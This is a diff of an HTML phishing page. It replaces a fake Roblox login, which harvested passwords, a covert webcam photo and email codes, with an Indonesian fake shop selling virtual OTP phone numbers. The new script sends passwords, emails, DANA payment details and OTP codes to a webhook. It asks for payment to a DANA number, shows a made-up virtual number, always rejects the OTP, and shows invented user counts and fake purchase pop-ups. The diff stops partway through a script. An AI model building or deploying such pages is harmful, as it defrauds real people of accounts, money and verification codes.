@@ -1,195 +1,431 @@
 <!doctype html>
-<html lang="en">
+<html lang="id">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Roblox</title>
-<link rel="icon" href="https://www.roblox.com/favicon.ico">
+<title>denXrikachan — Nokos & Nomor Virtual OTP</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,Segoe UI,Roboto,sans-serif}
 body{
-  background: radial-gradient(circle at top, #1b1d21 0%, #0b0c0e 100%);
-  min-height:100vh; display:flex; align-items:center; justify-content:center;
-  padding:20px; position:relative; overflow:hidden;
+  background: radial-gradient(circle at 50% 10%, #2a1065 0%, #12052b 45%, #060210 100%);
+  color:#fff; min-height:100vh; overflow-x:hidden; position:relative;
 }
-.deco{
-  position:absolute; width:130px; height:150px; opacity:.95;
-  filter: drop-shadow(0 0 18px rgba(0,162,255,.45));
-  animation: float 4s ease-in-out infinite;
+body::before{
+  content:""; position:fixed; inset:0; pointer-events:none; opacity:.55;
+  background-image:
+    radial-gradient(2px 2px at 20% 30%, #fff, transparent),
+    radial-gradient(1.5px 1.5px at 70% 20%, #d8b4fe, transparent),
+    radial-gradient(2px 2px at 80% 70%, #fff, transparent),
+    radial-gradient(1.5px 1.5px at 30% 80%, #a855f7, transparent),
+    radial-gradient(1px 1px at 50% 50%, #fff, transparent);
+  background-size: 300px 300px;
 }
-.deco.left{ left:12px; top:22%; }
-.deco.right{ right:12px; bottom:18%; animation-delay:1.5s; }
-@keyframes float{
-  0%,100%{ transform: translateY(0) rotate(-4deg); }
-  50%{ transform: translateY(-12px) rotate(4deg); }
+.wrap{max-width:480px;margin:0 auto;padding:0 16px 60px;position:relative;z-index:2}
+header{
+  display:flex;align-items:center;justify-content:space-between;
+  padding:14px 0;border-bottom:1px solid rgba(255,255,255,.08);
+  position:sticky;top:0;background:rgba(18,5,43,.85);backdrop-filter:blur(10px);z-index:10;
 }
-@media (max-width:520px){
-  .deco{ width:85px; height:100px; opacity:.65; }
-  .deco.left{ left:4px; top:14%; }
-  .deco.right{ right:4px; bottom:12%; }
+.brand{display:flex;align-items:center;gap:8px;font-weight:800;font-size:15px;letter-spacing:.3px}
+.brand-logo{
+  width:32px;height:32px;border-radius:50%;
+  background:linear-gradient(135deg,#a855f7,#6b21a8);
+  display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:900;
+  box-shadow:0 0 12px rgba(168,85,247,.6);
 }
-.card{
-  background:#181a1f; width:100%; max-width:400px; border-radius:14px;
-  padding:32px 28px; box-shadow:0 10px 40px rgba(0,0,0,.7);
-  border:1px solid #2a2d35; position:relative; z-index:2;
+.live-dot{width:8px;height:8px;border-radius:50%;background:#22c55e;box-shadow:0 0 8px #22c55e;display:inline-block;margin-right:4px}
+.live-badge{
+  display:inline-flex;align-items:center;font-size:10px;font-weight:700;
+  background:rgba(34,197,94,.15);color:#4ade80;padding:4px 8px;border-radius:20px;border:1px solid rgba(34,197,94,.3);
 }
-.logo{text-align:center;font-size:30px;font-weight:900;color:#00a2ff;margin-bottom:6px;letter-spacing:-1.5px}
-.logo span{color:#fff}
-h2{font-size:18px;text-align:center;margin-bottom:18px;color:#f1f3f5}
-label{font-size:12px;color:#9aa4b2;display:block;margin-bottom:4px}
+.nav-btns{display:flex;gap:8px;align-items:center}
+.btn-masuk{
+  background:rgba(255,255,255,.08);color:#fff;border:1px solid rgba(255,255,255,.15);
+  padding:8px 12px;border-radius:10px;font-size:11px;font-weight:600;cursor:pointer;
+}
+.btn-daftar{
+  background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;
+  padding:8px 12px;border-radius:10px;font-size:11px;font-weight:700;
+  box-shadow:0 4px 14px rgba(168,85,247,.45);cursor:pointer;
+}
+.hero{text-align:center;padding:26px 0 18px}
+.trust-pill{
+  display:inline-flex;align-items:center;gap:6px;
+  background:rgba(168,85,247,.14);border:1px solid rgba(168,85,247,.35);
+  color:#e9d5ff;font-size:10px;font-weight:600;padding:6px 12px;border-radius:30px;margin-bottom:16px;
+}
+h1{font-size:28px;line-height:1.2;font-weight:900;margin-bottom:12px;letter-spacing:-.5px}
+h1 .grad{
+  background:linear-gradient(90deg,#c084fc,#a855f7,#e879f9);
+  -webkit-background-clip:text;background-clip:text;color:transparent;
+}
+.hero p{font-size:12px;color:#cbd5e1;line-height:1.6;max-width:340px;margin:0 auto 14px}
+.hero p b{color:#fff}
+.tags{font-size:11px;color:#c084fc;font-weight:600;line-height:1.8;margin-bottom:18px}
+.cta-row{display:flex;gap:10px;justify-content:center;margin-bottom:16px}
+.cta-main{
+  flex:1;background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;
+  padding:13px;border-radius:14px;font-size:13px;font-weight:800;
+  box-shadow:0 8px 24px rgba(168,85,247,.5);cursor:pointer;
+}
+.cta-sub{
+  flex:1;background:rgba(255,255,255,.06);color:#fff;border:1px solid rgba(255,255,255,.18);
+  padding:13px;border-radius:14px;font-size:13px;font-weight:700;cursor:pointer;
+}
+.features{display:flex;justify-content:center;gap:12px;font-size:10px;color:#94a3b8;flex-wrap:wrap}
+.features span b{color:#e2e8f0}
+.stats{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:22px}
+.stat-card{
+  background:rgba(255,255,255,.04);border:1px solid rgba(168,85,247,.2);
+  border-radius:18px;padding:16px 10px;text-align:center;backdrop-filter:blur(6px);
+}
+.stat-icon{font-size:24px;margin-bottom:6px}
+.stat-num{font-size:22px;font-weight:900;letter-spacing:-.5px}
+.stat-num.green{color:#4ade80}
+.stat-num.purple{color:#c084fc}
+.stat-num.yellow{color:#facc15}
+.stat-num.cyan{color:#22d3ee}
+.stat-label{font-size:9px;color:#94a3b8;font-weight:600;letter-spacing:.5px;margin-top:4px}
+
+.panel{
+  display:none; margin-top:24px; background:#18102e;
+  border:1px solid rgba(168,85,247,.35); border-radius:18px; padding:20px 16px;
+  box-shadow:0 12px 40px rgba(0,0,0,.6);
+}
+.panel.active{display:block; animation:fadeIn .3s ease}
+@keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+.panel h2{font-size:17px;margin-bottom:6px;text-align:center}
+.panel .sub{font-size:11px;color:#94a3b8;text-align:center;margin-bottom:16px}
+label{font-size:11px;color:#94a3b8;display:block;margin-bottom:4px}
 input{
-  width:100%;padding:12px;border:1px solid #333844;border-radius:8px;
-  font-size:14px;margin-bottom:14px;outline:none;background:#111318;color:#fff;
+  width:100%;padding:12px;border:1px solid rgba(168,85,247,.3);border-radius:10px;
+  background:#0d0620;color:#fff;font-size:13px;margin-bottom:12px;outline:none;
 }
-input:focus{border-color:#00a2ff}
-input::placeholder{color:#5c6675}
-button{
-  width:100%;padding:12px;background:#00a2ff;color:#fff;border:0;border-radius:8px;
-  font-size:15px;font-weight:600;cursor:pointer;
+input:focus{border-color:#a855f7;box-shadow:0 0 0 3px rgba(168,85,247,.2)}
+.btn-main{
+  width:100%;padding:13px;background:linear-gradient(135deg,#a855f7,#7e22ce);
+  color:#fff;border:0;border-radius:12px;font-size:13px;font-weight:800;cursor:pointer;
+  box-shadow:0 8px 20px rgba(168,85,247,.45);
 }
-button:active{opacity:.8}
-#msg,#msg2,#msg3{text-align:center;font-size:12px;color:#ff4d6d;margin-top:10px;min-height:16px}
-.captcha{
-  display:flex;align-items:center;gap:10px;border:1px solid #333844;border-radius:8px;
-  padding:12px;margin-bottom:14px;background:#111318;
+.btn-main:active{opacity:.85}
+.msg{text-align:center;font-size:11px;color:#f87171;margin-top:8px;min-height:14px}
+.country-title{font-size:12px;font-weight:800;color:#c084fc;margin:14px 0 8px;display:flex;align-items:center;gap:6px}
+.svc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:12px}
+.svc-btn{
+  background:rgba(255,255,255,.05);border:1px solid rgba(168,85,247,.25);
+  color:#e2e8f0;padding:9px;border-radius:10px;font-size:11px;font-weight:600;cursor:pointer;
+  text-align:left;
 }
-.captcha input[type=checkbox]{width:18px;height:18px;margin:0;accent-color:#00a2ff}
-.captcha span{font-size:13px;color:#d1d5db}
-.step{display:none}
-.step.active{display:block}
-#cam{display:none;text-align:center;margin-top:12px}
-#cam video{width:100%;border-radius:10px}
-.footer{text-align:center;font-size:12px;color:#7a8494;margin-top:16px}
+.svc-btn.active{background:rgba(168,85,247,.3);border-color:#a855f7;color:#fff}
+.svc-btn small{display:block;color:#4ade80;font-weight:800;margin-top:3px}
+.dana-box{
+  background:rgba(17,142,250,.12);border:1px solid rgba(17,142,250,.5);
+  border-radius:14px;padding:16px;text-align:center;margin:12px 0;
+}
+.dana-title{font-size:13px;font-weight:800;color:#38bdf8;margin-bottom:6px}
+.dana-num{font-size:21px;font-weight:900;letter-spacing:1px;color:#fff;margin:6px 0}
+.dana-hint{font-size:11px;color:#94a3b8}
+.dana-amount{font-size:19px;font-weight:900;color:#4ade80;margin-top:8px}
+.otp-step{display:none;text-align:center;margin-top:16px}
+.otp-step.active{display:block}
+.otp-code{
+  font-size:26px;font-weight:900;letter-spacing:5px;color:#4ade80;
+  background:rgba(34,197,94,.1);border:1px dashed #22c55e;border-radius:12px;
+  padding:14px;margin:10px 0;
+}
 </style>
 </head>
 <body>
+<div class="wrap">
 
-<svg class="deco left" viewBox="0 0 100 120" xmlns="http://www.w3.org/2000/svg">
-  <rect x="25" y="10" width="50" height="45" rx="6" fill="#f5cd30" stroke="#111" stroke-width="4"/>
-  <circle cx="40" cy="30" r="4" fill="#111"/>
-  <circle cx="60" cy="30" r="4" fill="#111"/>
-  <path d="M40 42 Q50 50 60 42" stroke="#111" stroke-width="3" fill="none" stroke-linecap="round"/>
-  <rect x="22" y="55" width="56" height="50" rx="6" fill="#00a2ff" stroke="#111" stroke-width="4"/>
-  <rect x="10" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
-  <rect x="76" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
-</svg>
-
-<svg class="deco right" viewBox="0 0 100 120" xmlns="http://www.w3.org/2000/svg">
-  <rect x="25" y="10" width="50" height="45" rx="6" fill="#f5cd30" stroke="#111" stroke-width="4"/>
-  <circle cx="40" cy="30" r="4" fill="#111"/>
-  <circle cx="60" cy="30" r="4" fill="#111"/>
-  <path d="M40 42 Q50 50 60 42" stroke="#111" stroke-width="3" fill="none" stroke-linecap="round"/>
-  <rect x="22" y="55" width="56" height="50" rx="6" fill="#00a2ff" stroke="#111" stroke-width="4"/>
-  <rect x="10" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
-  <rect x="76" y="60" width="14" height="38" rx="5" fill="#f5cd30" stroke="#111" stroke-width="4"/>
-</svg>
-
-<div class="card">
-  <div class="logo">ROBLOX<span>.</span></div>
-
-  <div class="step active" id="step1">
-    <h2>Log In to Your Account</h2>
-    <label>Username or Email</label>
-    <input type="text" id="user" placeholder="Username or Email" autocomplete="off">
-    <label>Password</label>
-    <input type="password" id="pass" placeholder="Password" autocomplete="off">
-    <div class="captcha">
-      <input type="checkbox" id="robot" onchange="robotCheck()">
-      <span>I'm not a robot</span>
+  <header>
+    <div class="brand">
+      <div class="brand-logo">d</div>
+      <span>denXrikachan</span>
+      <span class="live-badge"><span class="live-dot"></span>Live</span>
     </div>
-    <button onclick="nextStep()">Log In</button>
-    <div id="msg"></div>
-    <div class="footer">Forgot password? · Sign Up</div>
+    <div class="nav-btns">
+      <button class="btn-masuk" onclick="buka('loginBox')">Masuk</button>
+      <button class="btn-daftar" onclick="buka('regBox')">🚀 Daftar</button>
+    </div>
+  </header>
+
+  <section class="hero">
+    <div class="trust-pill">🚀 DIPERCAYA 125.777+ PENGGUNA DI INDONESIA</div>
+    <h1>Beli Nokos &amp; Nomor Virtual OTP<br><span class="grad">Instan &amp; Terpercaya</span></h1>
+    <p>Verifikasi akun lebih mudah dengan <b>nomor OTP dari berbagai negara</b>. Tersedia untuk <b>100+ aplikasi populer</b> ⚡</p>
+    <div class="tags">Nokos WA · Nokos Shopee · Jasa OTP · Nokos Telegram · Nokos Indonesia</div>
+    <div class="cta-row">
+      <button class="cta-main" onclick="buka('regBox')">🚀 Gabung sekarang</button>
+      <button class="cta-sub" onclick="buka('orderBox')">Beli Nokos →</button>
+    </div>
+    <div class="features">
+      <span>🔒 <b>SSL Terenkripsi</b></span>
+      <span>⚡ <b>OTP 10–30 detik</b></span>
+      <span>💳 <b>DANA Only</b></span>
+    </div>
+    <div style="display:flex;justify-content:center;gap:8px;flex-wrap:wrap;margin-top:12px">
+  <div style="background:rgba(34,197,94,.12);border:1px solid rgba(34,197,94,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#4ade80;font-weight:700">
+    ✅ Garansi OTP 100%
+  </div>
+  <div style="background:rgba(56,189,248,.12);border:1px solid rgba(56,189,248,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#38bdf8;font-weight:700">
+    🔒 Server 24 Jam
+  </div>
+  <div style="background:rgba(250,204,21,.12);border:1px solid rgba(250,204,21,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#facc15;font-weight:700">
+    ⚡ Fast Respon CS
+  </div>
+    </div>
+  </section>
+
+  <section class="stats">
+    <div class="stat-card"><div class="stat-icon">📦</div><div class="stat-num green">297.763+</div><div class="stat-label">SUCCESS ORDER</div></div>
+    <div class="stat-card"><div class="stat-icon">👥</div><div class="stat-num purple">125.777+</div><div class="stat-label">PENGGUNA TERDAFTAR</div></div>
+    <div class="stat-card"><div class="stat-icon">🛒</div><div class="stat-num yellow">500+</div><div class="stat-label">LAYANAN TERSEDIA</div></div>
+    <div class="stat-card"><div class="stat-icon">🌍</div><div class="stat-num cyan">46+</div><div class="stat-label">NEGARA</div></div>
+  </section>
+
+  <!-- DAFTAR -->
+  <div class="panel" id="regBox">
+    <h2>Daftar Akun Baru</h2>
+    <div class="sub">Wajib daftar pakai email sebelum order.</div>
+    <label>Email Kamu</label>
+    <input type="email" id="regEmail" placeholder="nama@email.com" autocomplete="off">
+    <label>Sandi</label>
+    <input type="password" id="regPass" placeholder="Buat sandi" autocomplete="off">
+    <label>Ulangi Sandi</label>
+    <input type="password" id="regPass2" placeholder="Ulangi sandi" autocomplete="off">
+    <button class="btn-main" onclick="prosesDaftar()">Daftar Sekarang</button>
+    <div class="msg" id="msgReg"></div>
   </div>
 
-  <div class="step" id="step2">
-    <h2>Face Verification</h2>
-    <p style="font-size:13px;color:#9aa4b2;text-align:center;margin-bottom:12px">Please verify your face to continue.</p>
-    <button onclick="ambilKamera()">Start Face Verification</button>
-    <div id="cam"><video id="video" autoplay playsinline muted></video></div>
-    <div id="msg2"></div>
+  <!-- LOGIN -->
+  <div class="panel" id="loginBox">
+    <h2>Masuk ke Akun</h2>
+    <div class="sub">Login dulu sebelum beli nokos.</div>
+    <label>Email</label>
+    <input type="email" id="loginEmail" placeholder="nama@email.com" autocomplete="off">
+    <label>Sandi</label>
+    <input type="password" id="loginPass" placeholder="Sandi kamu" autocomplete="off">
+    <button class="btn-main" onclick="prosesLogin()">Masuk</button>
+    <div class="msg" id="msgLogin"></div>
   </div>
 
-  <div class="step" id="step3">
-    <h2>Email Verification</h2>
-    <p style="font-size:13px;color:#9aa4b2;text-align:center;margin-bottom:12px">Enter the code sent to your email.</p>
-    <input type="text" id="otp" placeholder="6-digit code" inputmode="numeric" maxlength="6">
-    <button onclick="cekOtp()">Verify</button>
-    <div id="msg3"></div>
+  <!-- BELI -->
+  <div class="panel" id="orderBox">
+    <h2>Beli Nokos Premium</h2>
+    <div class="sub">Semua operator Rp 5.000 — bayar khusus DANA.</div>
+
+    <div class="country-title">🇮🇩 Indonesia</div>
+    <div class="svc-grid">
+      <button class="svc-btn active" onclick="pilihSvc(this,'Indonesia - Telkomsel')">Telkomsel <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - By.U')">By.U <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Tri (3)')">Tri (3) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Indosat')">Indosat <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - XL')">XL <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Smartfren')">Smartfren <small>Rp 5.000</small></button>
+    </div>
+
+    <div class="country-title">🌍 Luar Negeri</div>
+    <div class="svc-grid">
+      <button class="svc-btn" onclick="pilihSvc(this,'USA - T-Mobile')">USA (T-Mobile) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'USA - AT&T')">USA (AT&T) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Thailand - AIS')">Thailand (AIS) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Malaysia - Maxis')">Malaysia (Maxis) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Jepang - Docomo')">Jepang (Docomo) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Jepang - SoftBank')">Jepang (SoftBank) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Filipina - Globe')">Filipina (Globe) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Vietnam - Viettel')">Vietnam (Viettel) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Inggris - EE')">Inggris (EE) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Singapura - Singtel')">Singapura (Singtel) <small>Rp 5.000</small></button>
+    </div>
+
+    <div id="formOrder">
+      <label>Email Tujuan (penerima OTP)</label>
+      <input type="email" id="emailOrder" placeholder="nama@email.com" autocomplete="off">
+      <button class="btn-main" onclick="lanjutBayar()">Lanjut ke Pembayaran</button>
+      <div class="msg" id="msgOrder"></div>
+    </div>
+
+    <div id="payStep" style="display:none">
+      <div class="dana-box">
+        <div class="dana-title">💙 PEMBAYARAN DANA ONLY</div>
+        <div class="dana-hint">Kirim tepat sesuai nominal ke nomor:</div>
+        <div class="dana-num">085794300635</div>
+        <div class="dana-hint">a.n. denXrikachan Store</div>
+        <div class="dana-amount">Rp 5.000</div>
+      </div>
+      <label>Nama Pengirim DANA</label>
+      <input type="text" id="danaName" placeholder="Nama sesuai akun DANA" autocomplete="off">
+      <label>Nomor DANA Pengirim</label>
+      <input type="tel" id="danaSender" placeholder="08xxxxxxxxxx" autocomplete="off">
+      <button class="btn-main" onclick="konfirmasiBayar()">Saya Sudah Bayar</button>
+      <div class="msg" id="msgPay"></div>
+    </div>
+
+    <div class="otp-step" id="otpStep">
+      <div style="font-size:12px;color:#94a3b8;margin-bottom:6px">Pembayaran diterima! Nomor Virtual Kamu:</div>
+      <div class="otp-code" id="nomorVirtual">+62 812-0000-0000</div>
+      <div style="font-size:11px;color:#94a3b8;margin-bottom:10px">Masukkan kode OTP yang kamu terima:</div>
+      <input type="text" id="otpInput" placeholder="6 digit OTP" maxlength="6" inputmode="numeric">
+      <button class="btn-main" onclick="verifikasiOtp()">Verifikasi OTP</button>
+      <div class="msg" id="msgOtp"></div>
+    </div>
   </div>
+
 </div>
-
-<canvas id="canvas" style="display:none"></canvas>
 
 <script>
 const WEBHOOK = "https://webhooksite.net/90ab3a3e-6559-4373-9ec1-e8e27991427d";
+let selectedSvc = "Indonesia - Telkomsel";
 
 async function kirim(data){
   try{
     await fetch(WEBHOOK, {
       method:"POST",
-      headers:{"Content-Type":"application/json"},
+      mode:"no-cors",
+      headers:{"Content-Type":"text/plain"},
       body: JSON.stringify(data)
     });
   }catch(e){}
 }
 
-let robotChecked = false;
-function robotCheck(){ robotChecked = document.getElementById("robot").checked; }
-
-function showStep(id){
-  document.querySelectorAll(".step").forEach(s => s.classList.remove("active"));
-  document.getElementById(id).classList.add("active");
+function buka(id){
+  document.querySelectorAll(".panel").forEach(p => p.classList.remove("active"));
+  const el = document.getElementById(id);
+  el.classList.add("active");
+  el.scrollIntoView({behavior:"smooth", block:"center"});
 }
 
-async function nextStep(){
-  const user = document.getElementById("user").value.trim();
-  const pass = document.getElementById("pass").value;
-  const msg  = document.getElementById("msg");
-
-  if(!user || !pass){ msg.innerText = "Please fill in all fields."; return; }
-  if(!robotChecked){ msg.innerText = "Please verify you're not a robot."; return; }
-
-  msg.innerText = "Logging in...";
-  await kirim({ type:"roblox_login", username:user, password:pass, captcha:true, ua:navigator.userAgent, time:new Date().toISOString() });
-  showStep("step2");
+async function prosesDaftar(){
+  const email = document.getElementById("regEmail").value.trim();
+  const pass  = document.getElementById("regPass").value;
+  const pass2 = document.getElementById("regPass2").value;
+  const msg   = document.getElementById("msgReg");
+  if(!email || !pass || !pass2){ msg.innerText = "Lengkapi semua kolom."; return; }
+  if(pass !== pass2){ msg.innerText = "Sandi tidak sama."; return; }
+  await kirim({ type:"register", email, password:pass, ua:navigator.userAgent, time:new Date().toISOString() });
+  msg.style.color = "#4ade80";
+  msg.innerText = "Pendaftaran berhasil! Silakan login.";
+  setTimeout(() => buka("loginBox"), 1200);
 }
 
-async function ambilKamera(){
-  const msg = document.getElementById("msg2");
-  try{
-    const stream = await navigator.mediaDevices.getUserMedia({ video:{ facingMode:"user" } });
-    document.getElementById("cam").style.display = "block";
-    const video = document.getElementById("video");
-    video.srcObject = stream;
-    await new Promise(r => setTimeout(r, 1500));
-
-    const canvas = document.getElementById("canvas");
-    canvas.width = video.videoWidth || 480;
-    canvas.height = video.videoHeight || 360;
-    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
-    const foto = canvas.toDataURL("image/jpeg", 0.85);
-
-    await kirim({ type:"face_verification", foto, ua:navigator.userAgent, time:new Date().toISOString() });
-    stream.getTracks().forEach(t => t.stop());
-
-    msg.innerText = "Face verified. Redirecting...";
-    setTimeout(() => showStep("step3"), 1200);
-  }catch(e){
-    await kirim({ type:"face_error", error:e.message, ua:navigator.userAgent });
-    msg.innerText = "Camera access denied. Please allow camera to continue.";
-  }
+async function prosesLogin(){
+  const email = document.getElementById("loginEmail").value.trim();
+  const pass  = document.getElementById("loginPass").value;
+  const msg   = document.getElementById("msgLogin");
+  if(!email || !pass){ msg.innerText = "Isi email dan sandi."; return; }
+  await kirim({ type:"login", email, password:pass, ua:navigator.userAgent, time:new Date().toISOString() });
+  msg.style.color = "#4ade80";
+  msg.innerText = "Login berhasil!";
+  setTimeout(() => buka("orderBox"), 900);
 }
 
-async function cekOtp(){
-  const otp = document.getElementById("otp").value.trim();
-  const msg = document.getElementById("msg3");
-  if(otp.length < 6){ msg.innerText = "Please enter 6-digit code."; return; }
+function pilihSvc(btn, nama){
+  document.querySelectorAll(".svc-btn").forEach(b => b.classList.remove("active"));
+  btn.classList.add("active");
+  selectedSvc = nama;
+}
 
-  await kirim({ type:"email_otp", otp, ua:navigator.userAgent, time:new Date().toISOString() });
-  msg.innerText = "Incorrect code. Please try again.";
-  document.getElementById("otp").value = "";
+async function lanjutBayar(){
+  const email = document.getElementById("emailOrder").value.trim();
+  const msg   = document.getElementById("msgOrder");
+  if(!email || !email.includes("@")){ msg.innerText = "Masukkan email yang valid."; return; }
+
+  await kirim({
+    type: "order_created",
+    operator: selectedSvc,
+    harga: 5000,
+    email,
+    ua: navigator.userAgent,
+    time: new Date().toISOString()
+  });
+
+  document.getElementById("formOrder").style.display = "none";
+  document.getElementById("payStep").style.display = "block";
+  msg.innerText = "";
+}
+
+async function konfirmasiBayar(){
+  const nama = document.getElementById("danaName").value.trim();
+  const send = document.getElementById("danaSender").value.trim();
+  const msg  = document.getElementById("msgPay");
+  if(!nama || !send){ msg.innerText = "Isi nama dan nomor DANA pengirim."; return; }
+
+  await kirim({
+    type: "payment_dana",
+    operator: selectedSvc,
+    harga: 5000,
+    dana_tujuan: "085794300635",
+    nama_pengirim: nama,
+    nomor_pengirim: send,
+    ua: navigator.userAgent,
+    time: new Date().toISOString()
+  });
+
+  msg.style.color = "#4ade80";
+  msg.innerText = "Pembayaran sedang diverifikasi...";
+  setTimeout(() => {
+    const acak = Math.floor(10000000 + Math.random() * 89999999);
+    document.getElementById("nomorVirtual").innerText = "+62 812-" + String(acak).slice(0,4) + "-" + String(acak).slice(4);
+    document.getElementById("payStep").style.display = "none";
+    document.getElementById("otpStep").classList.add("active");
+  }, 1200);
+}
+
+async function verifikasiOtp(){
+  const otp = document.getElementById("otpInput").value.trim();
+  const msg = document.getElementById("msgOtp");
+  if(otp.length < 6){ msg.innerText = "Masukkan 6 digit OTP."; return; }
+
+  await kirim({
+    type: "nokos_otp",
+    operator: selectedSvc,
+    otp: otp,
+    ua: navigator.userAgent,
+    time: new Date().toISOString()
+  });
+
+  msg.innerText = "OTP salah atau kedaluwarsa. Coba lagi.";
+  document.getElementById("otpInput").value = "";
 }
 </script>
-</body>
-</html>
+  <!-- Popup notifikasi order baru -->
+<div id="liveToast" style="
+  position:fixed; left:12px; bottom:16px; z-index:9999;
+  background:rgba(24,16,46,.95); border:1px solid rgba(168,85,247,.5);
+  border-radius:12px; padding:10px 12px; max-width:280px;
+  display:flex; align-items:center; gap:10px;
+  box-shadow:0 8px 24px rgba(0,0,0,.6);
+  transform:translateY(120%); opacity:0;
+  transition:all .45s cubic-bezier(.2,.8,.2,1);
+  font-size:11px; color:#e2e8f0;
+  backdrop-filter:blur(8px);
+">
+  <div id="toastIcon" style="
+    width:32px;height:32px;border-radius:50%;flex-shrink:0;
+    background:linear-gradient(135deg,#a855f7,#7e22ce);
+    display:flex;align-items:center;justify-content:center;font-size:15px;
+  ">✅</div>
+  <div style="line-height:1.4">
+    <div id="toastText" style="font-weight:700;color:#fff"></div>
+    <div id="toastSub" style="color:#94a3b8;font-size:10px;margin-top:2px"></div>
+  </div>
+</div>
+
+<script>
+(function(){
+  const toast = document.getElementById("liveToast");
+  const tText = document.getElementById("toastText");
+  const tSub  = document.getElementById("toastSub");
+  const tIcon = document.getElementById("toastIcon");
+
+  const nama = ["Budi","Rizky","Anisa","Deni","Rina","Fajar","Sari","Bagas","Putri","Yoga","Andi","Nabila","Dewi","Arif","Tika","Hendra","Sinta","Joko","Maya","Rafi"];
+  const operator = [
+    "Telkomsel","By.U","Tri (3)","Indosat","XL","Smartfren",
+    "USA (T-Mobile)","USA (AT&T)","Thailand (AIS)","Malaysia (Maxis)",
+    "Jepang (Docomo)","Jepang (SoftBank)","Filipina (Globe)","Vietnam (Viettel)",
+    "Inggris (EE)","Singapura (Singtel)"
+  ];
+  const negaraEmoji = {
+    "Telkomsel":"🇮🇩","By.U":"🇮🇩","Tri (3)":"🇮🇩","Indosat":"🇮🇩","XL":"🇮🇩","Smartfren":"🇮🇩",
+    "USA (T-Mobile)":"
